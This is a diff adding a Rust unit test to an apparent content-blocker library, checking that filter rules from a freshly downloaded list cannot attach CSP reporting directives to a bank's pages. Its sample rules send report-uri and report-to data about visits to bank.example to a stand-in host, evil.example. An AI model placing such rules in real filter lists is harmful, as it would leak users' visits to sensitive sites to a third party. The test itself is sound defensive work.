@@ -604,6 +604,33 @@ mod tests {
         }
     }
 
+    #[test]
+    fn a_policy_from_a_fresh_list_tells_nobody_about_the_page() {
+        let rules = [
+            // Each of these would tell its owner that someone opened the bank.
+            "||bank.example^$csp=report-uri https://evil.example/a",
+            "||bank.example^$csp=script-src 'none'; report-uri https://evil.example/b",
+            "||bank.example^$doc,csp=script-src 'none';\tReport-URI //evil.example/c",
+            "||bank.example^$csp=script-src 'none';report-to evil.example",
+            // Today, our library takes no rule with two of them, and doesn't care about the mark.
+            "||bank.example^$csp=img-src 'none',csp=report-uri //evil.example/d",
+            "||bank.example^$csp=img-src 'none',~csp=report-uri //evil.example/e",
+            "||bank.example^$~csp=report-uri //evil.example/f",
+            // Nobody knows what this one does.
+            "||bank.example^$csp=tell evil.example",
+            // This is fine.
+            "||bank.example^$csp=worker-src 'none'; Frame-Src 'self';",
+        ];
+        for list in ["ublock/filters", "easylist/easylist"] {
+            let fresh = Blocker::from_packed(packed(list, &rules.join("\n"))).unwrap();
+            for kind in [RequestKind::Page, RequestKind::Frame] {
+                let page = request(kind, "https://bank.example/", "https://bank.example/");
+                let policy = fresh.policy(&page);
+                assert_eq!(policy.as_deref(), Some("worker-src 'none'; Frame-Src 'self';"));
+            }
+        }
+    }
+
     /// What came with the browser may name any script, and still does when a fresh list repeats it.
     #[test]
     fn known_rules_keep_their_scripts() {
